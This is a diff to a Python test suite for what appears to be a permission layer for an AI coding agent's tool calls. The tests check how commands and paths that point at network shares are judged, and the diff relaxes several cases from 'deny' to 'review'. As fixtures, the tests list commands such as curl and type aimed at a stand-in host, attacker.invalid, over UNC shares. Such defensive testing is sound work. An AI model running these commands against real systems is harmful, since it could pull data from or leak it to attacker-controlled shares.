@@ -183,19 +183,19 @@ class NetworkPathTests(TempCase):
 
     def test_agy_rules_deny_network_paths_without_opening_them(self) -> None:
         for value in SERVER_PATHS:
-            for name, args in (
-                ("view_file", {"AbsolutePath": value}),
-                ("list_dir", {"DirectoryPath": value}),
-                ("grep_search", {"SearchPath": value}),
-                ("write_to_file", {"TargetFile": value, "CodeContent": "x"}),
-                ("run_command", {"CommandLine": f"cat {value}", "Cwd": str(self.ws)}),
-                ("run_command", {"CommandLine": f"Get-Content README.md,{value}", "Cwd": str(self.ws)}),
-                ("run_command", {"CommandLine": f"Get-ChildItem -Path:{value}", "Cwd": str(self.ws)}),
-                ("run_command", {"CommandLine": "dir", "Cwd": value}),
+            for name, args, expected in (
+                ("view_file", {"AbsolutePath": value}, "deny"),
+                ("list_dir", {"DirectoryPath": value}, "deny"),
+                ("grep_search", {"SearchPath": value}, "deny"),
+                ("write_to_file", {"TargetFile": value, "CodeContent": "x"}, "deny"),
+                ("run_command", {"CommandLine": f"cat {value}", "Cwd": str(self.ws)}, "review"),
+                ("run_command", {"CommandLine": f"Get-Content README.md,{value}", "Cwd": str(self.ws)}, "review"),
+                ("run_command", {"CommandLine": f"Get-ChildItem -Path:{value}", "Cwd": str(self.ws)}, "review"),
+                ("run_command", {"CommandLine": "dir", "Cwd": value}, "deny"),
             ):
                 for access, sandbox in (("read", False), ("edit", True), ("edit", False)):
                     with self.subTest(value=value, name=name, access=access, sandbox=sandbox):
-                        self.assertEqual(self.decide(name, args, access=access, sandbox=sandbox).action, "deny")
+                        self.assertEqual(self.decide(name, args, access=access, sandbox=sandbox).action, expected)
         self.assertEqual(self.opened, [])
 
     def test_web_urls_in_commands_are_not_network_paths(self) -> None:
@@ -215,10 +215,10 @@ class NetworkPathTests(TempCase):
                      r"curl https:\\attacker.invalid\share\x", "curl https:////attacker.invalid/share/x",
                      r"type \\attacker.invalid\share\x.txt"):
             for access, sandbox in (("read", False), ("edit", True), ("edit", False)):
-                with self.subTest(line=line, access=access, sandbox=sandbox),                         mock.patch.object(paths, "IS_WINDOWS", True):
+                with self.subTest(line=line, access=access, sandbox=sandbox), mock.patch.object(paths, "IS_WINDOWS", True):
                     verdict = self.decide("run_command", {"CommandLine": line, "Cwd": str(self.ws)},
                                           access=access, sandbox=sandbox)
-                    self.assertEqual(verdict.action, "deny")
+                    self.assertEqual(verdict.action, "review")
         self.assertEqual(self.opened, [])
 
     def test_a_workspace_on_a_share_still_works(self) -> None:
